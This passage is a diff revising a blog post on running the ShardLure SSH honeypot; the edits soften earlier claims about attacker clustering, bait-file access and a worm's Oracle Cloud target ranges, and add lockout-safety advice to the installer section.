-The 48-hour experiment was grepping JSON files. ShardLure's actor clustering turned 1,120 IPs into 59 HASSH fingerprints into meaningful actor groups. The `crypto_target` playbook, the `fast_dictionary_spray` classification, the distinction between `opportunistic` and `service_account_enum` -- none of that was visible when I was manually parsing logs. The data was always there. I just couldn't see it through the grep.
+1,120 source IPs, 59 HASSH fingerprints, 1,303 actor groups. Three different counts, none of them a bot census. The payoff was being able to pick out the Solana usernames or compare how fast different groups tried passwords. The data was always there. I just couldn't see it through the grep.
 
-**4. Bait files work, but slowly.**
+**4. The bait files had a quiet five days.**
 
-ShardLure plants fake `.env` files, AWS credentials, and deploy keys in Cowrie's virtual filesystem. Over five days, 594 sessions downloaded the fake `authorized_keys` file from various home directories (the mdrfckr campaign overwriting it). The bait files in `/opt/app/.env` and `/home/deploy/.ssh/id_rsa` were accessed by bots running `ls -la /` and similar recon, but no bot specifically sought them out and exfiltrated them. The bots are optimised for key planting and miner deployment, not data theft. They don't read `.env` files because they don't care about your Stripe API keys. They care about your CPU cores. This is, oddly, a relief.
+ShardLure plants fake `.env` files, AWS credentials and deploy keys in Cowrie's virtual filesystem. I saw downloads of `authorized_keys` in 594 sessions, alongside all those attempts to overwrite it. I didn't see anyone specifically fetch `/opt/app/.env` or `/home/deploy/.ssh/id_rsa`. Listing `/` doesn't count as reading my fake Stripe keys. The CPU got considerably more attention.
 
-**5. Oracle Cloud free tier is still specifically on the menu.**
+**5. Oracle Cloud ranges were on the menu.**
 
-The bendi.py worm's target list at `del.sou.pp.ua/ip_ranges.txt` still contains Oracle Cloud CIDR ranges. Multiple Oracle Cloud IPs appeared as both attackers and targets. The free tier has become a self-sustaining botnet ecosystem -- compromised VMs scanning for more free-tier VMs, in an infinite loop. If you have an Oracle Cloud free-tier instance with port 22 open and password auth enabled, you are not "at risk." You are "already compromised and contributing to the problem."
+The bendi.py target list at `del.sou.pp.ua/ip_ranges.txt` included Oracle Cloud CIDR ranges. Several Oracle Cloud IPs in my source logs also fell within those ranges. That's an interesting overlap. It doesn't tell me whether the worm was picking out free-tier machines or whether those source machines were infected.
 
 * * *
 
 ## The tool
 
-ShardLure is [open source](https://github.com/hett-patell/ShardLure), MIT licensed, and runs on a single VPS with no external dependencies beyond Cowrie and Go.
+ShardLure is [open source](https://github.com/hett-patell/ShardLure) and MIT licensed. I ran it on a single VPS with Cowrie, Go, Python and systemd.
 
-If you want to run your own:
+Here's how I started the installer for this run:
 
 ```bash
 git clone https://github.com/hett-patell/shardlure.git
@@ -537,7 +533,7 @@ cd shardlure
 sudo python3 scripts/shardlure.py run
 ```
 
-The installer handles Cowrie setup, SSH port migration, host key regeneration, bait file planting, and systemd service creation. It will not move SSH off port 22 unless it can verify you have an `authorized_keys` file, and it rolls back the sshd config automatically if the new one fails `sshd -t`. No "locked myself out at 2am" stories.
+On my VM the installer set up Cowrie, moved real SSH, regenerated Cowrie's host keys, planted bait files and created systemd services. The version I used checked for `authorized_keys` before moving SSH and had a rollback for a failed `sshd -t`. Neither check proves your key works or that you can reach the new port. Keep your existing session open until you've logged in through a second one, and have console access handy. I prefer my 2am lockout stories to be about other people.
 
 The live mode tails Cowrie logs and journal events straight into the globe dashboard:
 
@@ -551,8 +547,8 @@ Keep the dashboard on Tailscale or a VPN. The dashboard is not bait. Do not get 
 
 ## Teardown
 
-The honeypot is still running as you read this. The data continues to accumulate. Somewhere in Shanghai, `47.117.148.169` is still trying to log in as root every seven minutes. In Eygelshoven, three IPs on the same /24 are still collaborating on what can only be described as a distributed art project in failed authentication. In Madrid, `188.84.0.25` has now tried 8,343 times and shows no signs of stopping.
+I didn't tear it down. As I write this, the honeypot is still running. I check the dashboard most mornings with coffee. There's something strangely grounding about watching the globe fill with red arcs while I try to remember how to spell Eygelshoven.
 
-I check the dashboard most mornings with coffee. Not because I expect to find a breach -- nothing is getting through key-only auth and a fake filesystem. But because there's something strangely grounding about watching the globe fill with red arcs and knowing that, while you slept, 200 machines in 12 countries tried to break into your server and all of them failed.
+Five days in, I still couldn't tell you how many bots visited. But I could tell you I'd seen that ridiculous RSA key before, and this time I didn't have to write any Python to find it.
 
 The internet is still a loud neighbourhood. But now I have a better peephole. And it spins.
